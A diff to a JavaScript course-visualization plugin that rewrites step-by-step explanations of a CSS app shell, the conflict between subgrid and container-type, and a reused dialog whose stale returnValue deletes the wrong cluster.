+                step("When the card is too narrow for the name's <code>14rem</code> and the long button, <code>flex-wrap</code> moves the button to a second line, <code>12px</code> below.",
+                    factRow("line 1", [{ t: "avatar", c: "is-done" }, { t: "name", c: "is-done" }]),
+                    factRow("line 2", [{ t: "Kontoeinstellungen bearbeiten", c: "is-act" }])),
+                step("At <code>175%</code> text everything needs more height. <code>min-block-size: 72px</code> is only a minimum, so the header grows and nothing is clipped.",
+                    factRow("height", [{ t: "72px minimum", c: "is-cmp" }, { t: "grows with content", c: "is-done" }]),
+                    factRow("clipped text", [{ t: "none", c: "is-done" }])),
+                step("<b>Conclusion.</b> A few defensive lines handle all four inputs at once: crop images, let text shrink and wrap, keep a gap and set minimum sizes, not fixed ones.",
+                    head(it("cropped", "is-done"), it("wrapped", "is-done"), it("own space", "is-done"))),
             ]);
         },
     };
 
     VIZ["t45-app-shell-blueprint"] = {
         title: "End-to-End Production App Shell: Landmarks, @layer, Grid, subgrid & Top Layer",
-        legend: [["lg-act", "assembling architectural layer"], ["lg-done", "verified production contract"]],
+        legend: [["lg-act", "layer being added"], ["lg-done", "in place"]],
         build() {
             const W = 800, H = 220;
             const nodes = {
-                html: { x: 24, y: 20, w: 230, h: 44, label: "1. HTML Landmark Spine", sub: "Skip-link + header/nav/main + status" },
-                layer: { x: 284, y: 20, w: 230, h: 44, label: "2. @layer + oklch Tokens", sub: "reset->tokens->base->comp->util" },
-                shell: { x: 544, y: 20, w: 230, h: 44, label: "3. 100dvh Grid Shell", sub: "240px minmax(0, 1fr) + sticky" },
-                cards: { x: 140, y: 132, w: 240, h: 46, label: "4. subgrid + @container", sub: "Outer subgrid -> inner .card-body cqi" },
-                top: { x: 430, y: 132, w: 240, h: 46, label: "5. Top-Layer Overlays", sub: "[popover] + anchor-scope + <dialog>" },
+                html: { x: 24, y: 20, w: 230, h: 44, label: "1. HTML landmarks", sub: "skip link, header, nav, main" },
+                layer: { x: 284, y: 20, w: 230, h: 44, label: "2. @layer + tokens", sub: "reset to utilities" },
+                shell: { x: 544, y: 20, w: 230, h: 44, label: "3. Grid page shell" },
+                cards: { x: 140, y: 132, w: 240, h: 46, label: "4. Cards", sub: "subgrid + @container" },
+                top: { x: 430, y: 132, w: 240, h: 46, label: "5. Overlays", sub: "dialog, popover, anchor" },
             };
             const edges = [
                 { a: "html", b: "layer" }, { a: "layer", b: "shell" },
                 { a: "shell", b: "cards" }, { a: "shell", b: "top" },
             ];
+            const step = (n, e, note) => ({ stage: scene(W, H, nodes, edges, { n, e }), note });
+            const d = "n-done";
             return trace([
-                {
-                    stage: scene(W, H, nodes, edges, { n: { html: "n-act", layer: "n-act" }, e: { "html>layer": "e-act" } }),
-                    note: "Layers 1–2: Start with skip-link + semantic landmarks in HTML and lock <code>@layer reset, tokens, base, components, utilities</code> with <code>light-dark()</code> <code>oklch</code> tokens.",
-                },
-                {
-                    stage: scene(W, H, nodes, edges, { n: { html: "n-done", layer: "n-done", shell: "n-act" }, e: { "html>layer": "e-done", "layer>shell": "e-act" } }),
-                    note: "Layer 3: Outer responsive shell upgrades at <code>@media (width &gt;= 56rem)</code> to <code>240px minmax(0, 1fr)</code> with <code>100dvh</code> sticky nav and <code>@media print</code> unclip.",
-                },
-                {
-                    stage: scene(W, H, nodes, edges, { n: { html: "n-done", layer: "n-done", shell: "n-done", cards: "n-act" }, e: { "shell>cards": "e-act" } }),
-                    note: "Layer 4: Outer <code>.metric-card</code> spans 3 <code>subgrid</code> rows while inner <code>.card-body</code> establishes <code>container-type: inline-size</code> so both work together!",
-                },
-                {
-                    stage: scene(W, H, nodes, edges, { n: { html: "n-done", layer: "n-done", shell: "n-done", cards: "n-done", top: "n-done" }, e: { "shell>cards": "e-done", "shell>top": "e-done" } }),
-                    note: "<b>Conclusion.</b> Combining semantic HTML, <code>@layer</code> tokens, <code>minmax(0, 1fr)</code> Grid, separated <code>subgrid</code>/<code>@container</code> nodes, and Top-Layer anchors produces resilient modern web apps.",
-                },
-            ]);
+                step({}, {}, "A monitoring dashboard is built in five layers. Each layer of the platform has one job, so one can change without breaking the others."),
+                step({ html: "n-act" }, {}, "First the HTML: a skip link, <code>header</code>, <code>nav</code>, <code>main id=\"main\" tabindex=\"-1\"</code> and a <code>role=\"status\"</code> region. It already works with keyboard and screen reader."),
+                step({ html: d, layer: "n-act" }, { "html>layer": "e-act" }, "Then the cascade order: <code>@layer reset, tokens, base, components, utilities</code>. A later layer beats an earlier one, whatever the specificity."),
+                step({ html: d, layer: "n-act" }, { "html>layer": "e-done" }, "The tokens layer sets <code>color-scheme: light dark</code> and colors with <code>light-dark()</code>, so both themes come from one set of names."),
+                step({ html: d, layer: d, shell: "n-act" }, { "html>layer": "e-done", "layer>shell": "e-act" }, "The page shell is one column on phones. From <code>56rem</code> it becomes <code>240px minmax(0, 1fr)</code> with a sticky sidebar; <code>minmax(0, 1fr)</code> stops wide logs from widening the page."),
+                step({ html: d, layer: d, shell: d, cards: "n-act" }, { "html>layer": "e-done", "layer>shell": "e-done", "shell>cards": "e-act" }, "Cards share header, body and footer rows with <code>subgrid</code>. The inner <code>.card-body</code> is the query container, so a card adapts to its own width."),
+                step({ html: d, layer: d, shell: d, cards: d, top: "n-act" }, { "html>layer": "e-done", "layer>shell": "e-done", "shell>cards": "e-done", "shell>top": "e-act" }, "Menus use <code>popover</code> with anchor positioning and modals use <code>&lt;dialog&gt;</code>. They open in the top layer, above everything, with no <code>z-index</code> fight."),
+                step({ html: d, layer: d, shell: d, cards: d, top: d }, { "html>layer": "e-done", "layer>shell": "e-done", "shell>cards": "e-done", "shell>top": "e-done" }, "Two more modes to check: in print the sidebar is hidden and the shell becomes a block; in forced colors the transparent borders and outlines become visible."),
+                step({ html: d, layer: d, shell: d, cards: d, top: d }, { "html>layer": "e-done", "layer>shell": "e-done", "shell>cards": "e-done", "shell>top": "e-done" }, "<b>Conclusion.</b> Semantic HTML, ordered layers, a safe Grid shell, self-adapting cards and top-layer overlays each do one job, and together they make a resilient app."),
+            ].map((f, i) => i === 7
+                ? { stage: stackHTML(f.stage, factRow("also works in", [{ t: "print", c: "is-done" }, { t: "forced colors", c: "is-done" }])), note: f.note }
+                : i === 8
+                    ? { stage: stackHTML(f.stage, factRow("result", [{ t: "one job per layer", c: "is-done" }])), note: f.note }
+                    : f));
         },
     };
 
     VIZ["q45-app-shell-integration"] = {
         title: "Resolving the subgrid + container-type: inline-size Containment Conflict",
-        legend: [["lg-out", "contain:layout cancels subgrid!"], ["lg-done", "subgrid + @container both active"]],
+        legend: [["lg-act", "current step"], ["lg-out", "subgrid lost"], ["lg-done", "both work"]],
         options: [
             { value: "split", label: "Optimal: Outer .metric-card (subgrid) -> Inner .card-body (@container)" },
             { value: "same", label: "Baseline Bug: subgrid + container-type on Same .metric-card" },
         ],
         build(opt = "split") {
+            const step = (note, ...parts) => ({ stage: stackHTML(...parts), note });
+            const rows = (a, b, ca, cb) => panesHTML([
+                { title: "Card A", items: [{ text: "header " + a[0], cls: ca }, { text: "body " + a[1], cls: ca }, { text: "footer " + a[2], cls: ca }] },
+                { title: "Card B", items: [{ text: "header " + b[0], cls: cb }, { text: "body " + b[1], cls: cb }, { text: "footer " + b[2], cls: cb }] },
+            ]);
+            const sub = [".metric-card {", "  display: grid;", "  grid-row: span 3;", "  grid-template-rows: subgrid;", "}"];
+            const shared = ["64px", "120px", "32px"];
             if (opt === "same") {
+                const bad = [".metric-card {", "  display: grid;", "  grid-row: span 3;", "  grid-template-rows: subgrid;", "  container-type: inline-size;", "}"];
                 return trace([
-                    {
-                        stage: rowHTML("Conflicting Rule", [{ t: ".metric-card { grid-row: span 3; grid-template-rows: subgrid; container-type: inline-size }", c: "is-act" }]),
-                        note: "Developer puts both <code>subgrid</code> and <code>container-type: inline-size</code> on the exact same <code>.metric-card</code> element.",
-                    },
-                    {
-                        stage: rowHTML("Spec Invariant", [{ t: "container-type: inline-size creates an independent formatting context", c: "is-out" }]),
-                        note: "An independent formatting context cannot share its parent's row tracks, so <code>subgrid</code> computes to <code>none</code>!",
-                    },
-                    {
-                        stage: rowHTML("Visual Regression", [{ t: "grid-template-rows: subgrid falls back to normal independent tracks -> headers misalign!", c: "is-out" }]),
-                        note: "Cross-card row alignment silently stops working across the entire dashboard.",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Move container-type: inline-size one level inward onto .card-body!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never declare <code>subgrid</code> and <code>container-type: inline-size</code> on the exact same DOM node.",
-                    },
+                    step("Card A has a one-line title, card B a two-line title. With <code>subgrid</code> both cards use the parent's rows, so headers line up.",
+                        codeHTML(sub, { 3: "is-act" }),
+                        rows(shared, shared, "is-done", "is-done")),
+                    step("Now the chart should adapt to the card width, so <code>container-type: inline-size</code> is added to the same <code>.metric-card</code>.",
+                        codeHTML(bad, { 4: "is-act" })),
+                    step("A query container starts an independent formatting context. Its inside layout is sealed off from the parent.",
+                        codeHTML(bad, { 4: "is-act" }),
+                        factRow("card", [{ t: "independent context", c: "is-act" }])),
+                    step("A sealed box cannot share the parent's row tracks, so <code>subgrid</code> has no effect. DevTools shows the computed rows as <code>none</code>.",
+                        codeHTML(bad, { 3: "is-out", 4: "is-act" }),
+                        factRow("computed", [{ t: "grid-template-rows: none", c: "is-bad" }])),
+                    step("Each card now sizes its own rows. The two-line title makes card B's header taller.",
+                        rows(["32px", "120px", "32px"], ["64px", "120px", "32px"], "is-cmp", "is-out")),
+                    step("The bodies start at different heights. There is no error message, the rows just stop lining up.",
+                        factRow("body starts at", [{ t: "A: 32px", c: "is-bad" }, { t: "B: 64px", c: "is-bad" }])),
+                    step("The fix: keep <code>subgrid</code> on the card and move <code>container-type</code> one level in, to <code>.card-body</code>.",
+                        codeHTML([".metric-card { grid-template-rows: subgrid }", ".card-body   { container-type: inline-size }"], { 0: "is-done", 1: "is-done" })),
+                    step("<b>Conclusion.</b> One element cannot be both a row subgrid and an inline-size container. Give the two jobs to two elements.",
+                        factRow("same element", [{ t: "subgrid lost", c: "is-bad" }]),
+                        factRow("two elements", [{ t: "both work", c: "is-done" }])),
                 ]);
             }
+            const tree = ["<article class=\"metric-card\">", "  <header>...</header>", "  <div class=\"card-body\">chart</div>", "  <footer>...</footer>", "</article>"];
             return trace([
-                {
-                    stage: rowHTML("1. Outer Card (subgrid)", [{ t: ".metric-card { display: grid; grid-row: span 3; grid-template-rows: subgrid }", c: "is-done" }]),
-                    note: "Step 1: Keep <code>.metric-card</code> free of containment so <code>&lt;header&gt;</code>, <code>.card-body</code>, and <code>&lt;footer&gt;</code> align across sibling cards!",
-                },
-                {
-                    stage: rowHTML("2. Inner Body (@container)", [{ t: ".card-body { container: card-body / inline-size } (sits cleanly inside subgrid Row 2!)", c: "is-done" }]),
-                    note: "Step 2: <code>.card-body</code> measures the card's exact inline width without disrupting outer subgrid row sharing.",
-                },
-                {
-                    stage: rowHTML("3. Responsive Chart", [{ t: "@container card-body (inline-size >= 20rem) { .chart-layout { grid-template-columns: 1fr 120px } }", c: "is-done" }]),
-                    note: "Step 3: Charts inside <code>.card-body</code> switch from vertical legend to side legend whenever the card exceeds <code>20rem</code>!",
-                },
-                {
-                    stage: rowHTML("4. Top-Layer Card Menu", [{ t: "anchor-scope: --card-menu + popover='auto' escapes .card-body containment cleanly!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Splitting <code>subgrid</code> (outer card), <code>@container</code> (inner body), and Top-Layer <code>[popover]</code> (action menu) lets every modern CSS engine feature cooperate seamlessly.",
-                },
+                step("We want two things: rows that line up across cards, and a chart that reacts to the card's width. We use two elements for two jobs.",
+                    codeHTML(tree, { 0: "is-act", 2: "is-act" })),
+                step("The outer <code>.metric-card</code> spans <code>3</code> parent rows and takes them over with <code>subgrid</code>. It has no containment.",
+                    codeHTML(sub, { 2: "is-act", 3: "is-act" })),
+                step("Card B has a longer title. The shared header row grows for both cards, so bodies and footers start at the same height.",
+                    rows(shared, shared, "is-done", "is-done")),
+                step("The inner <code>.card-body</code> sits in row 2 and becomes the query container. It is only as wide as the card.",
+                    codeHTML([".card-body {", "  container: card-body / inline-size;", "}"], { 1: "is-act" }),
+                    rows(shared, shared, "is-done", "is-done")),
+                step("A narrow card, <code>18rem</code> of body width: the query is false, so the legend stays under the chart.",
+                    factRow("body width", [{ t: "18rem", c: "is-cmp" }]),
+                    factRow(">= 20rem ?", [{ t: "no", c: "is-cmp" }]),
+                    factRow("chart", [{ t: "legend below", c: "is-act" }])),
+                step("A wide card, <code>26rem</code>: the query is true and the legend moves to a <code>120px</code> side column.",
+                    codeHTML(["@container card-body (inline-size >= 20rem) {", "  .chart-layout { grid-template-columns: 1fr 120px }", "}"], { 1: "is-done" }),
+                    factRow("chart", [{ t: "chart | 120px legend", c: "is-done" }])),
+                step("A card menu with <code>popover=\"auto\"</code> opens in the top layer, so containment and grid cells cannot cut it off. <code>anchor-scope</code> keeps each card's anchor name separate.",
+                    factRow("menu", [{ t: "top layer", c: "is-done" }, { t: "anchor-scope: --card-menu", c: "is-act" }])),
+                step("<b>Conclusion.</b> Outer card for <code>subgrid</code>, inner body for <code>@container</code>, top layer for the menu. Each feature has its own element and they do not fight.",
+                    factRow("rows aligned", [{ t: "yes", c: "is-done" }]),
+                    factRow("chart adapts", [{ t: "yes", c: "is-done" }]),
+                    factRow("menu not clipped", [{ t: "yes", c: "is-done" }])),
             ]);
         },
     };
@@ -4619,21 +5196,39 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
         ],
         build(opt = "safe") {
             const safe = opt === "safe";
-            const grid = (rows) => dataGridHTML([["step", "returnValue", "effect"], ...rows], { "0,0": "is-head", "0,1": "is-head", "0,2": "is-head", [rows.length + ",0"]: "is-act", [rows.length + ",1"]: "is-act" });
-            const r1 = ["open for cluster-a", '""', "dialog is visible"];
-            const r2 = ["click Delete", '"delete"', "cluster-a deleted"];
-            const r3 = ["open for cluster-b", safe ? '"" (reset)' : '"delete" (old)', "dialog is visible"];
-            const r4 = ["press Escape", safe ? '""' : '"delete" (old)', safe ? "nothing happens" : "cluster-b deleted!"];
+            const head = ["event", "returnValue", "pendingId", "deleted"];
+            const step = (row, chip, c, note) => ({
+                stage: stackHTML(
+                    dataGridHTML([head, row], { "0,0": "is-head", "0,1": "is-head", "0,2": "is-head", "0,3": "is-head", "1,0": "is-act", "1,1": c }),
+                    rowHTML("dialog", [{ t: chip, c }])
+                ),
+                note,
+            });
+            const open = "open";
+            const shut = "closed";
+            if (safe) {
+                return [
+                    step(["page load", '""', "null", "[]"], shut, "is-cmp", "One dialog is reused for every cluster. <code>returnValue</code> is <code>\"\"</code> and no cluster ID is waiting."),
+                    step(["ask cluster-a", '""', '"cluster-a"', "[]"], open, "is-act", "The open function stores the ID, sets <code>returnValue = \"\"</code> and calls <code>showModal()</code>."),
+                    step(["click Delete", '"delete"', '"cluster-a"', "[]"], shut, "is-act", "The button's <code>value</code> becomes <code>returnValue</code> and the dialog closes. The <code>close</code> event fires."),
+                    step(["close handler", '"delete"', "null", '["cluster-a"]'], shut, "is-done", "The handler takes the ID, clears <code>pendingId</code>, sees <code>\"delete\"</code> and deletes <code>cluster-a</code>."),
+                    step(["idle", '"delete"', "null", '["cluster-a"]'], shut, "is-cmp", "After closing, the property still holds <code>\"delete\"</code>. Nothing clears it by itself."),
+                    step(["ask cluster-b", '"" (reset)', '"cluster-b"', '["cluster-a"]'], open, "is-done", "Before the second opening the code writes <code>\"\"</code> again. The old answer is gone."),
+                    step(["press Escape", '""', '"cluster-b"', '["cluster-a"]'], shut, "is-act", "<code>Escape</code> closes the dialog and brings no value, so <code>returnValue</code> stays <code>\"\"</code>."),
+                    step(["close handler", '""', "null", '["cluster-a"]'], shut, "is-done", "The handler sees <code>\"\"</code>, which is not <code>\"delete\"</code>, so <code>cluster-b</code> is kept. The pending ID is cleared."),
+                    step(["result", '""', "null", '["cluster-a"]'], "cluster-b still running", "is-done", "<b>Conclusion.</b> Reset <code>returnValue</code> before every opening and accept only <code>\"delete\"</code> as consent. The server must still check the permission."),
+                ];
+            }
             return [
-                { stage: grid([r1]), note: "The dialog opens for the first time. <code>returnValue</code> is an empty string." },
-                { stage: grid([r1, r2]), note: "The button inside <code>&lt;form method=\"dialog\"&gt;</code> writes its <code>value</code> into <code>returnValue</code> and closes the dialog. This is correct." },
-                { stage: grid([r1, r2, r3]), note: safe ? "The code sets <code>dialog.returnValue = \"\"</code> and only then calls <code>showModal()</code>. The old answer is gone." : "<code>showModal()</code> does not touch <code>returnValue</code>. The dialog is open and the property still says <code>\"delete\"</code>." },
-                {
-                    stage: stackHTML(grid([r1, r2, r3, r4]), rowHTML("cluster-b", [{ t: safe ? "still running" : "deleted without consent", c: safe ? "is-done" : "is-out" }])),
-                    note: safe
-                        ? "<b>Conclusion.</b> Escape brings no new value, so <code>returnValue</code> must be empty before each opening. Only the exact value <code>\"delete\"</code> counts as consent."
-                        : "<b>Conclusion.</b> By the HTML standard, closing with Escape leaves <code>returnValue</code> as it was. The <code>close</code> handler reads the old answer and deletes the wrong cluster.",
-                },
+                step(["page load", '""', "-", "[]"], shut, "is-cmp", "One dialog is reused for every cluster. At first <code>returnValue</code> is an empty string."),
+                step(["ask cluster-a", '""', "-", "[]"], open, "is-act", "The code calls <code>showModal()</code> and does not touch <code>returnValue</code>. On the first use it is still empty."),
+                step(["click Delete", '"delete"', "-", "[]"], shut, "is-act", "The button inside <code>&lt;form method=\"dialog\"&gt;</code> writes its <code>value</code> into <code>returnValue</code> and closes."),
+                step(["close handler", '"delete"', "-", '["cluster-a"]'], shut, "is-done", "The handler reads <code>\"delete\"</code> and deletes <code>cluster-a</code>. This is what the user wanted."),
+                step(["idle", '"delete"', "-", '["cluster-a"]'], shut, "is-cmp", "The dialog is closed, but the property keeps the value <code>\"delete\"</code>."),
+                step(["ask cluster-b", '"delete" (old)', "-", '["cluster-a"]'], open, "is-out", "<code>showModal()</code> does not reset it. A new question is on screen with the old answer still stored."),
+                step(["press Escape", '"delete" (old)', "-", '["cluster-a"]'], shut, "is-out", "The user says no with <code>Escape</code>. By the HTML standard this leaves <code>returnValue</code> unchanged."),
+                step(["close handler", '"delete" (old)', "-", '["cluster-a", "cluster-b"]'], "cluster-b deleted", "is-out", "The handler reads <code>\"delete\"</code> and cannot tell that it is old. <code>cluster-b</code> is deleted although the user cancelled."),
+                step(["result", '"delete"', "-", '["cluster-a", "cluster-b"]'], "deleted without consent", "is-out", "<b>Conclusion.</b> A reused dialog remembers its last answer. Set <code>returnValue = \"\"</code> before each <code>showModal()</code>."),
             ];
         },
     };
